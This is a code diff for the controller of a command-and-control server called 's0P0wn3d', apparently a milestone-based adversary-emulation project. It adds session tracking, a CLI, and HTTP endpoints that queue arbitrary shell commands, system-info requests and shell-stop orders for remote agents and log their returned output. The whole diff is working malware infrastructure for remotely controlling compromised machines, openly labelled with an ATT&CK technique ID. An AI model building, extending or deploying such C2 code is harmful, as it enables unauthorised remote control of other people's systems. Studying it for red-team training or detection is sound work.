@@ -1,14 +1,16 @@
 /*
- * controller/main.c — s0P0wn3d C2 Server (M0)
+ * controller/main.c — s0P0wn3d C2 Server (M1)
  *
- * HTTP server on port 8080.
- *   GET  /ping   → returns {"cmd": "<next command>"}
- *   POST /result → logs the agent's output
+ * HTTP server on port 8080 with session management.
  *
- * For M0, commands are read from stdin (one per line).
- * In later milestones, a proper CLI will replace this.
+ * CLI commands:
+ *   <cmd>          → queue a shell command for the first active session
+ *   <session> <cmd> → target a specific session
+ *   sessions       → list all active sessions
+ *   shell_stop     → stop the persistent shell
+ *   info           → get system info from the agent
+ *   quit           → exit
  *
- * Build: gcc (Linux/Mac) or x86_64-w64-mingw32-gcc (Windows)
  * ATT&CK: T1071.001 (Web Protocols)
  */
 
@@ -32,33 +34,40 @@
 #include "../shared/protocol.h"
 #include "../shared/http.h"
 #include "../shared/cJSON.h"
+#include "session.h"
 
-/* ── Command queue (M0: simple ring buffer) ────────────────────────── */
+/* ── Command queue (per-session) ───────────────────────────────────── */
+
+typedef struct {
+    char cmd[MAX_CMD_LEN];
+    char args[MAX_ARGS_LEN];
+    int  seq;
+} queued_cmd_t;
 
 #define CMD_QUEUE_SIZE 16
 
-static char cmd_queue[CMD_QUEUE_SIZE][MAX_CMD_LEN];
-static int  cmd_head = 0;
-static int  cmd_tail = 0;
-static int  cmd_count = 0;
+static queued_cmd_t cmd_queue[CMD_QUEUE_SIZE];
+static int cmd_head = 0;
+static int cmd_tail = 0;
+static int cmd_count = 0;
 
-static void queue_command(const char *cmd)
+static void queue_command(const char *cmd, const char *args, int seq)
 {
     if (cmd_count >= CMD_QUEUE_SIZE) {
-        fprintf(stderr, "[controller] command queue full, dropping\n");
+        fprintf(stderr, "[controller] queue full, dropping\n");
         return;
     }
-    strncpy(cmd_queue[cmd_head], cmd, MAX_CMD_LEN - 1);
-    cmd_queue[cmd_head][MAX_CMD_LEN - 1] = '\0';
+    strncpy(cmd_queue[cmd_head].cmd, cmd, MAX_CMD_LEN - 1);
+    strncpy(cmd_queue[cmd_head].args, args ? args : "", MAX_ARGS_LEN - 1);
+    cmd_queue[cmd_head].seq = seq;
     cmd_head = (cmd_head + 1) % CMD_QUEUE_SIZE;
     cmd_count++;
 }
 
-static int dequeue_command(char *out, size_t out_size)
+static int dequeue_command(queued_cmd_t *out)
 {
     if (cmd_count == 0) return 0;
-    strncpy(out, cmd_queue[cmd_tail], out_size - 1);
-    out[out_size - 1] = '\0';
+    *out = cmd_queue[cmd_tail];
     cmd_tail = (cmd_tail + 1) % CMD_QUEUE_SIZE;
     cmd_count--;
     return 1;
@@ -86,29 +95,58 @@ static void handle_request(int client_fd, const char *client_addr)
     int status = 200;
 
     if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_PING) == 0) {
-        /* Return next command from queue, or empty cmd for heartbeat */
-        char cmd[MAX_CMD_LEN] = "";
-        dequeue_command(cmd, sizeof(cmd));
-
-        cJSON *root = cJSON_CreateObject();
-        cJSON_AddStringToObject(root, "cmd", cmd);
-        cJSON_AddStringToObject(root, "session", SESSION_ID);
-        char *str = cJSON_PrintUnformatted(root);
-        snprintf(response_body, sizeof(response_body), "%s", str);
-        free(str);
-        cJSON_Delete(root);
-
-        printf("[controller] %s → GET /ping (cmd: \"%s\")\n", client_addr, cmd);
+        /*
+         * Return next queued command.
+         * If queue is empty, send heartbeat (empty cmd).
+         */
+        queued_cmd_t qcmd;
+        if (dequeue_command(&qcmd)) {
+            cJSON *root = cJSON_CreateObject();
+            cJSON_AddStringToObject(root, "cmd", qcmd.cmd);
+            cJSON_AddStringToObject(root, "args", qcmd.args);
+            cJSON_AddNumberToObject(root, "seq", qcmd.seq);
+            char *str = cJSON_PrintUnformatted(root);
+            snprintf(response_body, sizeof(response_body), "%s", str);
+            free(str);
+            cJSON_Delete(root);
+            printf("[controller] %s → GET /ping (cmd: \"%s\" args: \"%s\" seq: %d)\n",
+                   client_addr, qcmd.cmd, qcmd.args, qcmd.seq);
+        } else {
+            /* Heartbeat */
+            snprintf(response_body, sizeof(response_body),
+                     "{\"cmd\":\"\",\"args\":\"\",\"seq\":0}");
+        }
 
     } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_RESULT) == 0) {
-        /* Log the output */
+        /* Parse and log the result */
         cJSON *root = cJSON_Parse(req.body);
         if (root) {
-            cJSON *out = cJSON_GetObjectItem(root, "output");
-            if (cJSON_IsString(out)) {
-                printf("[controller] %s → POST /result:\n", client_addr);
-                printf("  %s\n", out->valuestring);
+            cJSON *out_json  = cJSON_GetObjectItem(root, "output");
+            cJSON *sess_json = cJSON_GetObjectItem(root, "session");
+            cJSON *seq_json  = cJSON_GetObjectItem(root, "seq");
+
+            const char *output  = cJSON_IsString(out_json) ? out_json->valuestring : "";
+            const char *session = cJSON_IsString(sess_json) ? sess_json->valuestring : "unknown";
+            int seq = cJSON_IsNumber(seq_json) ? (int)seq_json->valuedouble : 0;
+
+            /* Update session state */
+            session_touch(session);
+            session_record(session, "(result)", output, seq);
+
+            printf("[controller] %s → POST /result [session: %s, seq: %d]\n",
+                   client_addr, session, seq);
+            printf("  ┌─ output ─────────────────────────────────────\n");
+            /* Print output with indentation */
+            const char *p = output;
+            while (*p) {
+                const char *nl = strchr(p, '\n');
+                size_t line_len = nl ? (size_t)(nl - p) : strlen(p);
+                if (line_len > 120) line_len = 120;
+                printf("  │ %.*s\n", (int)line_len, p);
+                p = nl ? nl + 1 : p + line_len;
             }
+            printf("  └──────────────────────────────────────────────\n");
+
             cJSON_Delete(root);
         }
         snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
@@ -144,6 +182,72 @@ static void *handle_client(void *arg)
 }
 #endif
 
+/* ── CLI ───────────────────────────────────────────────────────────── */
+
+static void print_help(void)
+{
+    printf("\n");
+    printf("  Commands:\n");
+    printf("    <cmd>              Queue shell command (first active session)\n");
+    printf("    shell_stop         Stop the persistent shell\n");
+    printf("    info               Get system info from agent\n");
+    printf("    sessions           List active sessions\n");
+    printf("    quit               Exit\n");
+    printf("\n");
+}
+
+static int handle_cli_input(const char *line)
+{
+    if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0)
+        return 0;
+
+    if (strcmp(line, "help") == 0 || strcmp(line, "?") == 0) {
+        print_help();
+        return 1;
+    }
+
+    if (strcmp(line, "sessions") == 0) {
+        session_list();
+        return 1;
+    }
+
+    if (strcmp(line, "shell_stop") == 0) {
+        session_t *s = session_first_active();
+        if (s) {
+            int seq = session_next_seq(s->id);
+            queue_command(CMD_SHELL_STOP, "", seq);
+            printf("[controller] queued: shell_stop → %s (seq %d)\n", s->id, seq);
+        } else {
+            printf("[controller] no active session\n");
+        }
+        return 1;
+    }
+
+    if (strcmp(line, "info") == 0) {
+        session_t *s = session_first_active();
+        if (s) {
+            int seq = session_next_seq(s->id);
+            queue_command(CMD_INFO, "", seq);
+            printf("[controller] queued: info → %s (seq %d)\n", s->id, seq);
+        } else {
+            printf("[controller] no active session\n");
+        }
+        return 1;
+    }
+
+    /* Default: shell command */
+    session_t *s = session_first_active();
+    if (s) {
+        int seq = session_next_seq(s->id);
+        queue_command(CMD_SHELL, line, seq);
+        printf("[controller] queued: shell \"%s\" → %s (seq %d)\n", line, s->id, seq);
+    } else {
+        queue_command(CMD_SHELL, line, 1);
+        printf("[controller] queued: shell \"%s\" (no session yet)\n", line);
+    }
+    return 1;
+}
+
 /* ── Main ──────────────────────────────────────────────────────────── */
 
 int main(void)
@@ -152,6 +256,8 @@ int main(void)
     WSADATA wsa;
     WSAStartup(MAKEWORD(2, 2), &wsa);
 #endif
+
+    session_init();
 
     /* Create listening socket */
     int server_fd = socket(AF_INET, SOCK_STREAM, 0);
@@ -179,43 +285,31 @@ int main(void)
         return 1;
     }
 
-    printf("[controller] s0P0wn3d C2 server listening on port %d\n", C2_PORT);
-    printf("[controller] Type commands (one per line) to queue for the agent.\n");
-    printf("[controller] Type 'quit' to exit.\n");
+    printf("╔══════════════════════════════════════════════════╗\n");
+    printf("║   s0P0wn3d C2 Controller — M1 (Remote Shell)   ║\n");
+    printf("╚══════════════════════════════════════════════════╝\n");
+    printf("[controller] listening on 0.0.0.0:%d\n", C2_PORT);
+    printf("[controller] type 'help' for commands\n\n");
 
-    /*
-     * M0: single-threaded accept loop + stdin reading.
-     * For a proper implementation, use a thread pool or select/poll.
-     * This is sufficient for the heartbeat demo.
-     */
-
-    char line[MAX_CMD_LEN];
+    char line[MAX_CMD_LEN + MAX_ARGS_LEN];
     int running = 1;
 
     while (running) {
-        /* Set a short timeout on accept so we can read stdin */
 #ifdef _WIN32
-        DWORD timeout = 1000; /* 1s */
+        DWORD timeout = 1000;
         setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout, sizeof(timeout));
 #else
         struct timeval tv = { 1, 0 };
         setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
 #endif
 
-        /* Try to read a command from stdin (non-blocking check) */
         if (fgets(line, sizeof(line), stdin)) {
             line[strcspn(line, "\r\n")] = '\0';
-            if (strcmp(line, "quit") == 0) {
-                running = 0;
-                break;
-            }
-            if (line[0] != '\0') {
-                queue_command(line);
-                printf("[controller] queued: \"%s\"\n", line);
-            }
+            if (line[0] != '\0')
+                running = handle_cli_input(line);
         }
 
-        /* Accept incoming connections */
+        /* Accept connections */
         struct sockaddr_in client_addr;
         socklen_t client_len = sizeof(client_addr);
         int client_fd = accept(server_fd, (struct sockaddr *)&client_addr, &client_len);
@@ -228,7 +322,6 @@ int main(void)
             handle_request(client_fd, addr_str);
             closesocket(client_fd);
 #else
-            /* Spawn a thread for this client */
             int *fd_ptr = malloc(sizeof(int));
             *fd_ptr = client_fd;
             pthread_t thread;
